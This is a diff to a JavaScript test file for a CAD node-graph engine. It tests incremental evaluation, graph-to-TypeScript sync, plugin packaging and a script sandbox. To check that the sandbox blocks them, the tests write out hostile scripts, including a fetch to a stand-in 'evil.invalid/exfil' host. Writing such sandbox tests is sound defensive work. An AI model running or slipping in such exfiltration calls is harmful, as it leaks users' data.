@@ -19,6 +19,13 @@ import {
   compileCopilotGraphToBrep,
   runCopilot30PromptBenchmark,
   CadNodeGraphEngine,
+  compileNodeGraphToTypeScript,
+  parseTypeScriptToNodeGraph,
+  runSandboxedCadScript,
+  generateCustomFeatureUiBindings,
+  packagePluginForMarketplace,
+  buildAcousticDiffuserNodeGraph,
+  renderNodeGraphSvg,
   PlmVault,
 } from '../dist/index.js';
 
@@ -219,6 +226,95 @@ test('#1579 CadNodeGraphEngine evaluates DAG visual scripts and enforces plugin 
     capabilities: ['export-mesh'],
     nodes: [],
   }), /ungranted capability/);
+});
+
+test('#1579 61-node acoustic diffuser incremental dirty-propagation (<50ms), Graph<->TS sync, 5/5 sandbox blocks & UI/marketplace SDK', () => {
+  const engine = new CadNodeGraphEngine(['read-geometry', 'emit-features', 'read-parameters']);
+  const graph = buildAcousticDiffuserNodeGraph({ panelWidthMM: 280, waveAmplitudeMM: 44, qrdPrime: 7 });
+  assert.ok(graph.nodes.length >= 50, `expected >= 50 nodes, got ${graph.nodes.length}`);
+
+  // Cold full evaluation
+  const cold = engine.evaluateIncremental(graph);
+  assert.equal(cold.recomputedCount, graph.nodes.length);
+  const asm = cold.outputs.get('g_assembly');
+  assert.equal(asm.cells.length, 49);
+
+  // Incremental drag on frame width: ALL 49 field cell nodes remain 100% cached!
+  const frameDragged = buildAcousticDiffuserNodeGraph({ panelWidthMM: 320, waveAmplitudeMM: 44, qrdPrime: 7 });
+  const incFrame = engine.evaluateIncremental(frameDragged);
+  assert.ok(incFrame.elapsedMs < 50, `incremental frame drag ${incFrame.elapsedMs}ms >= 50ms`);
+  assert.ok(incFrame.cachedCount >= 55, `expected >= 55 cached nodes, got ${incFrame.cachedCount}`);
+  assert.ok(incFrame.recomputedCount <= 5, `expected <= 5 dirty nodes, got ${incFrame.recomputedCount}`);
+
+  // Incremental drag on wave amplitude: frame branch stays cached & < 50 ms!
+  const ampDragged = buildAcousticDiffuserNodeGraph({ panelWidthMM: 320, waveAmplitudeMM: 62, qrdPrime: 7 });
+  const incAmp = engine.evaluateIncremental(ampDragged);
+  assert.ok(incAmp.elapsedMs < 50, `incremental amp drag ${incAmp.elapsedMs}ms >= 50ms`);
+  assert.ok(incAmp.cachedNodeIds.includes('g_frame'), 'frame branch should stay cached on wave slider drag');
+
+  // Bidirectional Node Graph <-> TypeScript round-trip sync
+  const tsSource = compileNodeGraphToTypeScript(ampDragged);
+  assert.ok(tsSource.includes('export function buildParametricModel'));
+  const roundTripped = parseTypeScriptToNodeGraph(tsSource);
+  assert.equal(roundTripped.nodes.length, ampDragged.nodes.length);
+  assert.equal(roundTripped.edges.length, ampDragged.edges.length);
+  const rtEngine = new CadNodeGraphEngine(['read-geometry', 'emit-features', 'read-parameters']);
+  const rtEval = rtEngine.evaluate(roundTripped);
+  assert.deepEqual(rtEval.outputs.get('g_assembly'), incAmp.outputs.get('g_assembly'));
+
+  // Sandboxed script execution: valid script passes + 5/5 hostile scripts blocked
+  const safeRes = runSandboxedCadScript(
+    'let total = 0; for (let i = 0; i < 4; i++) { ctx.allocBytes(256); ctx.emitSolid({ kind: "box", faces: 6 }); total += ctx.params.step; } return total;',
+    { step: 12 },
+  );
+  assert.equal(safeRes.ok, true);
+  assert.equal(safeRes.value, 48);
+  assert.equal(safeRes.solidsEmitted, 4);
+
+  const infLoop = runSandboxedCadScript('while (true) { }', {}, { maxLoopIterations: 500 });
+  assert.equal(infLoop.ok, false);
+  assert.equal(infLoop.violation.code, 'INFINITE_LOOP');
+
+  const domAttack = runSandboxedCadScript('return window.location.href;');
+  assert.equal(domAttack.ok, false);
+  assert.equal(domAttack.violation.code, 'FORBIDDEN_API');
+
+  const netAttack = runSandboxedCadScript('return fetch("https://evil.invalid/exfil");');
+  assert.equal(netAttack.ok, false);
+  assert.equal(netAttack.violation.code, 'FORBIDDEN_API');
+
+  const memAttack = runSandboxedCadScript('ctx.allocBytes(16 * 1024 * 1024); return 1;', {}, { maxMemoryBytes: 1024 * 1024 });
+  assert.equal(memAttack.ok, false);
+  assert.equal(memAttack.violation.code, 'MEMORY_BUDGET');
+
+  const geomAttack = runSandboxedCadScript('for (let i = 0; i < 10; i++) { ctx.emitSolid({ kind: "box", faces: 6 }); }', {}, { maxSolids: 4 });
+  assert.equal(geomAttack.ok, false);
+  assert.equal(geomAttack.violation.code, 'GEOMETRY_BUDGET');
+
+  // Custom feature UI auto-binding + version-pinned Marketplace package
+  const manifest = {
+    id: 'acoustic.qrd-diffuser',
+    name: 'QRD Acoustic Diffuser',
+    version: '1.2.0',
+    capabilities: ['read-parameters', 'emit-features'],
+    parameters: [
+      { id: 'panelWidthMM', label: 'Panel Width', kind: 'length', min: 160, max: 600, step: 10, defaultValue: 280, gizmo: 'linear-x' },
+      { id: 'waveAmplitudeMM', label: 'Wave Amplitude', kind: 'length', min: 10, max: 90, step: 2, defaultValue: 44, gizmo: 'linear-z' },
+      { id: 'twistAngleDeg', label: 'Twist Angle', kind: 'angle', min: -45, max: 45, step: 1, defaultValue: 0, gizmo: 'radial' },
+      { id: 'mirrorSymmetry', label: 'Mirror Symmetry', kind: 'toggle', defaultValue: true, gizmo: 'none' },
+      { id: 'mountFace', label: 'Mount Face', kind: 'face-selector', defaultValue: 'base.top', gizmo: 'none' },
+    ],
+    nodes: [{ type: 'acoustic.qrdWell', requiredCapabilities: ['emit-features'], evaluate: () => ({ ok: true }) }],
+  };
+  const ui = generateCustomFeatureUiBindings(manifest);
+  assert.equal(ui.controls.length, 5);
+  assert.equal(ui.gizmos.length, 3);
+  const pkg = packagePluginForMarketplace(manifest);
+  assert.ok(pkg.pinnedRef.startsWith('acoustic.qrd-diffuser@1.2.0#'));
+  assert.equal(pkg.verifiedDeterministic, true);
+
+  const svg = renderNodeGraphSvg(ampDragged, incAmp);
+  assert.ok(svg.startsWith('<svg') && svg.includes('NODE GRAPH'));
 });
 
 test('#1588 PlmVault computes multi-level BOM rollups, Where-Used ECO impact, and approval workflow', () => {
